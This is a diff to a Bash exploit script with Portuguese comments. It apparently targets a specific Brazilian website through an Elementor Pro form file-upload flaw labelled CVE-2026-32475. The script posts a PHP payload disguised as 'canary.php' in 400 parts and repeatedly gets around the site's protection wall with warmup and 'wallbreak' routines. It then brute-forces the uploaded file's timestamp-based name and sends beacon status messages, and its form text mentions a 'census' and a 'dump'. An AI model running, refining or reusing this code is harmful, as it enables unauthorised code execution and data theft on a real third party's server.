@@ -107,7 +107,7 @@ wallbreak(){
 }
 
 warmup(){
-  for r in $(seq 1 20); do
+  for r in $(seq 1 40); do
     pi=$(curl -s -o /dev/null -w '%{http_code}' --max-time 15 -A "$UA" "$BASE/")
     [[ "$pi" == "200" ]] && { log "warmup: E1 page=200 rodada $r"; return 0; }
     unlock; sleep 0.3
@@ -129,42 +129,69 @@ warmup(){
       pi=$(curl -s -o /dev/null -w '%{http_code}' --max-time 12 -A "$UA" "$BASE/")
       [[ "$pi" == "200" ]] && { log "warmup: E5 brute=200 rodada $r k=$k"; return 0; }
     done
+    (( r % 5 == 0 )) && { log "warmup: descanso 15s (rodada $r)"; sleep 15; }
     sleep 0.4
   done
   return 1
 }
 
+IDX="${1:-0}"
+
 log "=== CANARY START ==="
-beacon "canary-start ts=$(date -u +%s)"
-if ! warmup; then log "WARMUP FALHOU - abort"; beacon "canary-dead warmup=fail"; exit 1; fi
+beacon "canary-start ts=$(date -u +%s) idx=$IDX"
+# calib PRIMEIRO: forms/ acessível = oracle válido (a página pode estar no muro -
+# o que NÃO invalida o probe de forms/). warmup vira fallback, não porta de entrada.
 read -r pi pd < <(calibpair)
 log "calib: existe=$pi ausente=$pd"
 if [[ "$pi" != "200" || "$pd" != "404" ]]; then
-  wallbreak
+  log "calib ruim - warmup de socorro"
+  if ! warmup; then log "WARMUP FALHOU - abort"; beacon "canary-dead warmup=fail"; exit 1; fi
   read -r pi pd < <(calibpair)
   log "recalib: existe=$pi ausente=$pd"
+  if [[ "$pi" != "200" || "$pd" != "404" ]]; then
+    wallbreak
+    read -r pi pd < <(calibpair)
+    log "recalib2: existe=$pi ausente=$pd"
+  fi
+  if [[ "$pi" != "200" || "$pd" != "404" ]]; then
+    log "calib persistente ruim - abort"
+    beacon "canary-dead calib=fail"
+    exit 1
+  fi
 fi
 
 E0=$(printf '%08x' "$(date +%s)")
-log "epoch pre-upload: $E0"
+log "epoch pre-upload: $E0 (idx=$IDX)"
 
 POSTARGS=()
 for i in $(seq 1 $NPARTS); do POSTARGS+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=canary.php "); done
-resp=$(curl -s --retry 2 --retry-delay 2 -c "$OUT/wj.txt" -b "$OUT/wj.txt" --max-time 180 -A "$UA" -X POST "$AJAX" \
-  -F action=elementor_pro_forms_send_form \
-  -F post_id=47 -F form_id=29ea748 -F queried_id=47 \
-  -F "referer_title=Contato - Rota Verde Goias" \
-  -F "form_fields[name]=Canario CVE-2026-32475" \
-  -F "form_fields[email]=canario@example.com.br" \
-  -F "form_fields[message]=Canario decisivo: 400 partes payload2+census, epoch conhecido." \
-  -F "form_fields[assunto_ouvidoria]=Elogio" \
-  -F "form_fields[tipo_pessoa]=Pessoa fisica" \
-  -F "form_fields[field_1c798fe]=12.345.678/0001-90" \
-  -F "form_fields[field_9860879]=12.345.678/0001-90" \
-  -F "form_fields[field_15bd7d3]=(62)99999-9999" \
-  "${POSTARGS[@]}" 2>/dev/null)
+
+post_upload(){
+  curl -s --retry 2 --retry-delay 2 -c "$OUT/wj.txt" -b "$OUT/wj.txt" --max-time 240 -A "$UA" -X POST "$AJAX" \
+    -F action=elementor_pro_forms_send_form \
+    -F post_id=47 -F form_id=29ea748 -F queried_id=47 \
+    -F "referer_title=Contato - Rota Verde Goias" \
+    -F "form_fields[name]=Canario CVE-2026-32475 idx=$IDX" \
+    -F "form_fields[email]=canario@example.com.br" \
+    -F "form_fields[message]=Canario decisivo: 400 partes payload2+census+dump, epoch conhecido." \
+    -F "form_fields[assunto_ouvidoria]=Elogio" \
+    -F "form_fields[tipo_pessoa]=Pessoa fisica" \
+    -F "form_fields[field_1c798fe]=12.345.678/0001-90" \
+    -F "form_fields[field_9860879]=12.345.678/0001-90" \
+    -F "form_fields[field_15bd7d3]=(62)99999-9999" \
+    "${POSTARGS[@]}" 2>/dev/null
+}
+
+resp=$(post_upload)
 printf '%s' "$resp" > "$OUT/resp.json"
 log "resposta ($(wc -c < "$OUT/resp.json") B): $(head -c 400 "$OUT/resp.json" | tr '\n' ' ')"
+if head -c 20 "$OUT/resp.json" | grep -q '<'; then
+  log "resposta HTML (muro/challenge) - warmup + retry POST"
+  warmup || true
+  resp=$(post_upload)
+  printf '%s' "$resp" > "$OUT/resp.json"
+  log "resposta-retry ($(wc -c < "$OUT/resp.json") B): $(head -c 400 "$OUT/resp.json" | tr '\n' ' ')"
+fi
 E1=$(printf '%08x' "$(date +%s)")
 log "epoch pos-upload: $E1"
 
@@ -179,14 +206,12 @@ if [[ -n "$NAMES" ]]; then
   done <<< "$NAMES"
 fi
 
-# varredura: epochs {E0-3..E0+3} U {E1-3..E1+1+1} (skew de relogio + straddle do upload)
+# varredura: span REAL [E0-5 .. E1+5] - o upload preenche epoch a epoch (cada parte
+# usa o segundo corrente); +-5 cobre skew de relogio runner<->origin. Janela apertada
+# = mais budget por epoch (TBUDGET/NE).
+loE=$(( 0x$E0 - 5 )); hiE=$(( 0x$E1 + 5 ))
 EPOCHS=""
-for d in -3 -2 -1 0 1 2 3; do
-  v=$(printf '%08x' $(( 0x$E0 + d )) 2>/dev/null || true)
-  EPOCHS+="$v"$'\n'
-  v=$(printf '%08x' $(( 0x$E1 + d )) 2>/dev/null || true)
-  EPOCHS+="$v"$'\n'
-done
+for (( v=loE; v<=hiE; v++ )); do EPOCHS+=$(printf '%08x' "$v")$'\n'; done
 EPOCHS=$(printf '%s' "$EPOCHS" | grep -E '^[0-9a-f]{8}$' | sort -u)
 NE=$(grep -c . <<< "$EPOCHS")
 BUDGET=$(( TBUDGET / NE ))
